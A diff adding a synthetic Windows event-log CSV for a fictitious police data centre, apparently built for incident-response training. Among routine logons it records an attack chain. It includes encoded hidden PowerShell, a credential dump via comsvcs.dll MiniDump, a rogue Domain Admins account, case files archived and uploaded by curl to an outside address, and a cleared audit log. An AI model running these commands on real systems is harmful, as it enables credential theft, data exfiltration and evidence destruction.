@@ -1,0 +1,96 @@
+# SYNTHETIC TRAINING DATA - fictitious organisation 'Sample State Police Data Centre (SSPDC)'. Not real logs. Not evidence.
+TimeCreated,Computer,EventID,Channel,Account,LogonType,SourceIP,ProcessName,CommandLine,ServiceName,ShareName,Message,synthetic_flag
+2026-11-17T16:00:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:00:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:08:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:08:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:08:05+05:30,DC-01.sspdc.example,4625,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account failed to log on. Failure reason: Unknown user name or bad password.,SYNTHETIC
+2026-11-17T16:15:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:15:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:23:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:23:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:31:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:31:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:42:10+05:30,WS-HR-07.sspdc.example,4688,Security,SSPDC\hr.clerk1,,,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,EXCEL.EXE C:\Users\hr.clerk1\Downloads\Salary_Revision_Nov2026.xlsm,,,A new process has been created.,SYNTHETIC
+2026-11-17T16:42:31+05:30,WS-HR-07.sspdc.example,4688,Security,SSPDC\hr.clerk1,,,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,powershell.exe -NoP -W Hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAFkATgBUAEgARQBUAEkAQwApAA==,,,A new process has been created. Parent: EXCEL.EXE,SYNTHETIC
+2026-11-17T16:44:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:44:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:56:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T16:56:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:08:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:08:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:13:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:13:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:19:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:19:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:19:05+05:30,DC-01.sspdc.example,4625,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account failed to log on. Failure reason: Unknown user name or bad password.,SYNTHETIC
+2026-11-17T17:33:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:33:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:46:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:46:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:53:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T17:53:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:02:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:02:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:02:05+05:30,DC-01.sspdc.example,4625,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account failed to log on. Failure reason: Unknown user name or bad password.,SYNTHETIC
+2026-11-17T18:06:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:06:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:21:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:21:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:26:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:26:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:35:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:35:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:49:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T18:49:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:03:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:03:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:10:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:10:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:17:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:17:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:30:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:30:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:36:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:36:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\acc.clerk2,3,10.10.20.32,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:45:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:45:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:55:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T19:55:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-17T23:00:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\svc_backup,3,10.10.30.20,,,,,An account was successfully logged on. (scheduled backup from BKP-01),SYNTHETIC
+2026-11-18T01:30:05+05:30,FS-01.sspdc.example,4625,Security,SSPDC\Administrator,3,10.10.20.57,,,,,An account failed to log on. Failure reason: Unknown user name or bad password.,SYNTHETIC
+2026-11-18T01:30:14+05:30,FS-01.sspdc.example,4625,Security,SSPDC\Administrator,3,10.10.20.57,,,,,An account failed to log on. Failure reason: Unknown user name or bad password.,SYNTHETIC
+2026-11-18T01:30:23+05:30,FS-01.sspdc.example,4625,Security,SSPDC\Administrator,3,10.10.20.57,,,,,An account failed to log on. Failure reason: Unknown user name or bad password.,SYNTHETIC
+2026-11-18T01:30:32+05:30,FS-01.sspdc.example,4625,Security,SSPDC\Administrator,3,10.10.20.57,,,,,An account failed to log on. Failure reason: Unknown user name or bad password.,SYNTHETIC
+2026-11-18T01:34:02+05:30,WS-HR-07.sspdc.example,4648,Security,SSPDC\hr.clerk1,,10.10.30.10,C:\Windows\System32\cmd.exe,,,,A logon was attempted using explicit credentials. Target account: SSPDC\svc_backup Target server: FS-01,SYNTHETIC
+2026-11-18T01:35:10+05:30,FS-01.sspdc.example,4624,Security,SSPDC\svc_backup,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T01:35:11+05:30,FS-01.sspdc.example,4672,Security,SSPDC\svc_backup,,,,,,,Special privileges assigned to new logon. SeDebugPrivilege SeBackupPrivilege,SYNTHETIC
+2026-11-18T01:35:14+05:30,FS-01.sspdc.example,5140,Security,SSPDC\svc_backup,,10.10.20.57,,,,\\*\ADMIN$,A network share object was accessed.,SYNTHETIC
+2026-11-18T01:35:20+05:30,FS-01.sspdc.example,7045,System,LocalSystem,,,%SystemRoot%\PSEXESVC.exe,,PSEXESVC,,A service was installed in the system.,SYNTHETIC
+2026-11-18T01:38:40+05:30,FS-01.sspdc.example,4688,Security,SSPDC\svc_backup,,,C:\Windows\System32\rundll32.exe,"rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 624 C:\Users\Public\ls.dmp full",,,A new process has been created.,SYNTHETIC
+2026-11-18T01:52:03+05:30,DC-01.sspdc.example,4624,Security,SSPDC\svc_backup,3,10.10.30.10,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T01:52:04+05:30,DC-01.sspdc.example,4672,Security,SSPDC\svc_backup,,,,,,,Special privileges assigned to new logon. SeDebugPrivilege SeBackupPrivilege,SYNTHETIC
+2026-11-18T01:53:30+05:30,DC-01.sspdc.example,4720,Security,SSPDC\svc_backup,,,,,,,A user account was created. New account: SSPDC\helpdesk_tmp,SYNTHETIC
+2026-11-18T01:53:41+05:30,DC-01.sspdc.example,4728,Security,SSPDC\svc_backup,,,,,,,A member was added to a security-enabled global group. Member: helpdesk_tmp Group: Domain Admins,SYNTHETIC
+2026-11-18T02:05:12+05:30,FS-01.sspdc.example,4688,Security,SSPDC\svc_backup,,,C:\Users\Public\7z.exe,7z.exe a -mhe=on -p******** C:\Users\Public\arch_01.7z D:\Shares\CaseFiles\2026\*,,,A new process has been created.,SYNTHETIC
+2026-11-18T02:12:55+05:30,FS-01.sspdc.example,4688,Security,SSPDC\svc_backup,,,C:\Windows\System32\curl.exe,curl.exe -k -T C:\Users\Public\arch_01.7z https://198.51.100.77/upload,,,A new process has been created.,SYNTHETIC
+2026-11-18T02:50:09+05:30,FS-01.sspdc.example,1102,Security,SSPDC\svc_backup,,,,,,,The audit log was cleared.,SYNTHETIC
+2026-11-18T08:00:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:00:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:05:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:05:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:15:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:15:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:27:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:27:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:40:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:40:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\si.cyber1,3,10.10.20.71,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:52:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:52:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T08:52:05+05:30,DC-01.sspdc.example,4625,Security,SSPDC\asi.cyber2,3,10.10.20.72,,,,,An account failed to log on. Failure reason: Unknown user name or bad password.,SYNTHETIC
+2026-11-18T09:03:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T09:03:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T09:15:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T09:15:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T09:23:00+05:30,DC-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
+2026-11-18T09:23:02+05:30,FS-01.sspdc.example,4624,Security,SSPDC\hr.clerk1,3,10.10.20.57,,,,,An account was successfully logged on.,SYNTHETIC
